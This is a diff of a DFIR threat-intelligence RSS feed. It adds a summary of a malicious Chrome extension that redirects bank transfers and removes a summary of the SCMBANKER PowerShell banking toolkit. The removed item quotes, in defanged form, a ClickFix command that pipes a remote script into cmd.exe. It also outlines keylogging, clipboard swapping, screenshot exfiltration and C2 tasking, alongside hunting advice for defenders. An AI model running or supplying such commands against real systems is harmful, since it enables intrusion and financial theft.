@@ -5,8 +5,22 @@
     <link>https://x.com/DFIR_Radar</link>
     <description>Keeping DFIR Intelligence on your Radar. The latest DFIR research from hundreds of sources, ranked by relevance for practitioners.</description>
     <language>en</language>
-    <lastBuildDate>Sun, 13 Dec 2026 04:04:23 +0000</lastBuildDate>
+    <lastBuildDate>Sun, 13 Dec 2026 05:04:26 +0000</lastBuildDate>
     <atom:link href="https://falhumaid.github.io/DFIR_Radar_RSS/rss.xml" rel="self" type="application/rss+xml"/>
+    <item>
+      <title>Malicious Chrome extension secretly redirects your bank transfer</title>
+      <link>https://www.malwarebytes.com/blog/threat-intel/2026/12/malicious-chrome-extension-secretly-redirects-your-bank-transfer-to-attackers</link>
+      <description>Cleafy's WalletLink Chrome extension swaps payee details in transfers at 14 banking apps. Hunt for Cloud-named extensions and altered Chrome policy settings; IOCs are in the report.
+
+#DFIR_Radar | View on X: https://x.com/DFIR_Radar/status/2131978525146026024</description>
+      <content:encoded><![CDATA[<p>Cleafy&#x27;s WalletLink Chrome extension swaps payee details in transfers at 14 banking apps. Hunt for Cloud-named extensions and altered Chrome policy settings; IOCs are in the report.</p><p>#DFIR_Radar</p><p><a href="https://www.malwarebytes.com/blog/threat-intel/2026/12/malicious-chrome-extension-secretly-redirects-your-bank-transfer-to-attackers">Read the report</a> | <a href="https://x.com/DFIR_Radar/status/2131978525146026024">View on X</a></p>]]></content:encoded>
+      <dc:creator>Malwarebytes Labs</dc:creator>
+      <comments>https://x.com/DFIR_Radar/status/2131978525146026024</comments>
+      <category>MALWARE ANALYSIS</category>
+      <source url="https://x.com/DFIR_Radar/status/2131978525146026024">DFIR Radar</source>
+      <pubDate>Sun, 13 Dec 2026 05:04:26 +0000</pubDate>
+      <guid isPermaLink="false">2131978525146026024</guid>
+    </item>
     <item>
       <title>Ledger Urges Affected Users to Move Funds as Signing Flaw Risks Private Keys in 8 Crypto Apps</title>
       <link>https://thehackernews.com/2026/12/ledger-urges-affected-users-to-move.html</link>
@@ -2165,32 +2179,6 @@ Takeaway: scope this as two investigations. On the host, check browser history f
       <source url="https://x.com/DFIR_Radar/status/2130377658626355429">DFIR Radar</source>
       <pubDate>Tue, 08 Dec 2026 19:03:09 +0000</pubDate>
       <guid isPermaLink="false">2130377658626355429</guid>
-    </item>
-    <item>
-      <title>SCMBANKER - Analysis of PowerShell Toolkit</title>
-      <link>https://blog.pulsedive.com/scmbanker-analysis-of-powershell-toolkit/</link>
-      <description>SCMBANKER, a PowerShell toolkit aimed at customers of Mexican 🇲🇽 banks, fintechs, and crypto platforms, pairs a ClickFix lure with a live operator. The fraud works without the victim typing a password, and the code appears to be LLM-written.
-
-- Delivery: a fake verification page tells the victim to paste a command into the Run dialog: cmd /c curl -k hxxp://68.211.161[.]46/validation.txt | cmd.exe &amp; exit. That batch script opens Edge in kiosk mode on a fake Windows update page (fakeupdate[.]net) and loops UAC consent prompts every 20 seconds until the victim clicks Yes (T1548.002). It then locks the cursor with ClipCursor via PowerShell while it pulls the modules with bitsadmin (T1197), sets persistence, and forces a reboot (T1529).
-
-- Persistence and layout: an HKCU Run value named run launches run.vbs, and a copy of run.vbs also goes in the Startup folder (T1547.001). run.vbs starts 9 PowerShell scripts, then cursor2.exe to hide the mouse pointer. The open directory held 21 PowerShell scripts, one VBS, and one batch file. The zkt[.]zip archive has SHA256 b30cb0aa977aacdab94d2ef503186c8f0b2fc10d7cf0d7c7c0ada70c127dc7e8.
-
-- Fraud modules: jujuzkt.ps1 refreshes its config every 5 minutes from negratomasa2026[.]online and matches window titles against a bank keyword list. On a hit it POSTs the window title, hostname, and public IP (looked up via ipify) to avios2.php (avisos2.php in the IOC table). It then starts rotor1.ps1, which runs screen2.ps1 every 7 seconds for 5 minutes, about 42 captures per trigger (T1113). Each screen2.ps1 copy lands in the temp directory under a masquerade name like svchuost or RuntimeBruroker, with .exe swapped for four random digits plus .ps1. Screenshots are timestamped JPEGs in %TEMP%, uploaded to imagenes.php, then deleted. key.ps1 polls GetAsyncKeyState and sends keystrokes to logs.php (T1056.001). clip.ps1 checks the clipboard every 300 ms and swaps CLABE account numbers, and clip2.ps1 swaps 16-digit card numbers (T1115), so the payment goes to the attacker (T1657). There are also vishing lock screens and a redirect module, jujuzkt2.ps1, that sends victims to bancaporinternetbbmx[.]online.
-
-- C2 and tasking: cliente.ps1 POSTs a beacon to recData.php every 30 seconds and stores operator tasking in comando.txt and comentario.txt. The client GUID sits in C:\Users\Public\client_id.txt. avs.ps1 polls every 120 seconds for MSI URLs to install Remote Utilities (T1219). correr.ps1 runs operator PowerShell sent with a PS prefix. edifhjwe.ps1 polls every 40 seconds for a ZIP URL, saves it as %TEMP%\Agent_temp.zip, wipes most of C:\Users\Public\, and keeps state files (comando.txt, comentario.txt, id.txt, agent.txt, 99.kut). It then writes BOT ACTUALIZADO to comando.txt and relaunches run.vbs.
-
-- AI-assisted development: the report notes Spanish-language comments and banner-divided code sections as evidence the modules were built with an LLM, and says Elastic called this out. That could lower the barrier for custom banking tooling.
-
-Takeaway: triage hosts for the Run value and run.vbs in Startup, C:\Users\Public\client_id.txt and the state files above, stray timestamped JPEGs and .ps1 files in %TEMP% named like svchuost plus four digits, and bitsadmin or curl launched from cmd after a Run dialog paste. Deploy ClickFix mitigations, enable PowerShell Script Block Logging, and watch for clipboard access from scripts. Network hunt: 30-second POSTs to recData.php. Network IOCs (domains, IPs, URLs) are in the report's table, queryable in Pulsedive with threat=SCMBANKER and exportable as CSV, STIX 2.1, or JSON.
-
-#DFIR_Radar | View on X: https://x.com/DFIR_Radar/status/2130362480593355072</description>
-      <content:encoded><![CDATA[<p>SCMBANKER, a PowerShell toolkit aimed at customers of Mexican 🇲🇽 banks, fintechs, and crypto platforms, pairs a ClickFix lure with a live operator. The fraud works without the victim typing a password, and the code appears to be LLM-written.</p><p>- Delivery: a fake verification page tells the victim to paste a command into the Run dialog: cmd /c curl -k hxxp://68.211.161[.]46/validation.txt | cmd.exe &amp; exit. That batch script opens Edge in kiosk mode on a fake Windows update page (fakeupdate[.]net) and loops UAC consent prompts every 20 seconds until the victim clicks Yes (T1548.002). It then locks the cursor with ClipCursor via PowerShell while it pulls the modules with bitsadmin (T1197), sets persistence, and forces a reboot (T1529).</p><p>- Persistence and layout: an HKCU Run value named run launches run.vbs, and a copy of run.vbs also goes in the Startup folder (T1547.001). run.vbs starts 9 PowerShell scripts, then cursor2.exe to hide the mouse pointer. The open directory held 21 PowerShell scripts, one VBS, and one batch file. The zkt[.]zip archive has SHA256 b30cb0aa977aacdab94d2ef503186c8f0b2fc10d7cf0d7c7c0ada70c127dc7e8.</p><p>- Fraud modules: jujuzkt.ps1 refreshes its config every 5 minutes from negratomasa2026[.]online and matches window titles against a bank keyword list. On a hit it POSTs the window title, hostname, and public IP (looked up via ipify) to avios2.php (avisos2.php in the IOC table). It then starts rotor1.ps1, which runs screen2.ps1 every 7 seconds for 5 minutes, about 42 captures per trigger (T1113). Each screen2.ps1 copy lands in the temp directory under a masquerade name like svchuost or RuntimeBruroker, with .exe swapped for four random digits plus .ps1. Screenshots are timestamped JPEGs in %TEMP%, uploaded to imagenes.php, then deleted. key.ps1 polls GetAsyncKeyState and sends keystrokes to logs.php (T1056.001). clip.ps1 checks the clipboard every 300 ms and swaps CLABE account numbers, and clip2.ps1 swaps 16-digit card numbers (T1115), so the payment goes to the attacker (T1657). There are also vishing lock screens and a redirect module, jujuzkt2.ps1, that sends victims to bancaporinternetbbmx[.]online.</p><p>- C2 and tasking: cliente.ps1 POSTs a beacon to recData.php every 30 seconds and stores operator tasking in comando.txt and comentario.txt. The client GUID sits in C:\Users\Public\client_id.txt. avs.ps1 polls every 120 seconds for MSI URLs to install Remote Utilities (T1219). correr.ps1 runs operator PowerShell sent with a PS prefix. edifhjwe.ps1 polls every 40 seconds for a ZIP URL, saves it as %TEMP%\Agent_temp.zip, wipes most of C:\Users\Public\, and keeps state files (comando.txt, comentario.txt, id.txt, agent.txt, 99.kut). It then writes BOT ACTUALIZADO to comando.txt and relaunches run.vbs.</p><p>- AI-assisted development: the report notes Spanish-language comments and banner-divided code sections as evidence the modules were built with an LLM, and says Elastic called this out. That could lower the barrier for custom banking tooling.</p><p>Takeaway: triage hosts for the Run value and run.vbs in Startup, C:\Users\Public\client_id.txt and the state files above, stray timestamped JPEGs and .ps1 files in %TEMP% named like svchuost plus four digits, and bitsadmin or curl launched from cmd after a Run dialog paste. Deploy ClickFix mitigations, enable PowerShell Script Block Logging, and watch for clipboard access from scripts. Network hunt: 30-second POSTs to recData.php. Network IOCs (domains, IPs, URLs) are in the report&#x27;s table, queryable in Pulsedive with threat=SCMBANKER and exportable as CSV, STIX 2.1, or JSON.</p><p>#DFIR_Radar</p><p><a href="https://blog.pulsedive.com/scmbanker-analysis-of-powershell-toolkit/">Read the report</a> | <a href="https://x.com/DFIR_Radar/status/2130362480593355072">View on X</a></p>]]></content:encoded>
-      <dc:creator>Pulsedive</dc:creator>
-      <comments>https://x.com/DFIR_Radar/status/2130362480593355072</comments>
-      <category>MALWARE ANALYSIS</category>
-      <source url="https://x.com/DFIR_Radar/status/2130362480593355072">DFIR Radar</source>
-      <pubDate>Tue, 08 Dec 2026 18:02:51 +0000</pubDate>
-      <guid isPermaLink="false">2130362480593355072</guid>
     </item>
   </channel>
 </rss>
